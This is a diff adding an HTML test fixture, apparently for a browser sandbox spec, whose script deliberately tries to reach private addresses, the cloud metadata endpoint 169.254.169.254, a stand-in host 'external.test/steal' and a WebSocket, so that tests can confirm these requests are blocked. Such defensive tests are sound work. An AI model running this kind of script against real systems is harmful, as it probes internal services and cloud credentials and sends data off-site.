@@ -1,0 +1,16 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <!-- Spec 22 (T2, T3): a hostile page. Its JavaScript tries to reach private addresses, another
+       local server, a cloud metadata address, an off-site host and a WebSocket. None may leave the browser. -->
+  <meta charset="utf-8">
+  <title>Hostile JavaScript fixture that tries to reach private addresses</title>
+  <script>
+    const target = new URLSearchParams(location.search).get("other") || "";
+    const tries = [target + "/private", "http://169.254.169.254/latest/meta-data/", "http://external.test/steal"];
+    for (const u of tries) fetch(u).catch(() => {});
+    try { new WebSocket(target.replace("http", "ws") + "/ws"); } catch {}
+  </script>
+</head>
+<body><h1>Hostile</h1></body>
+</html>
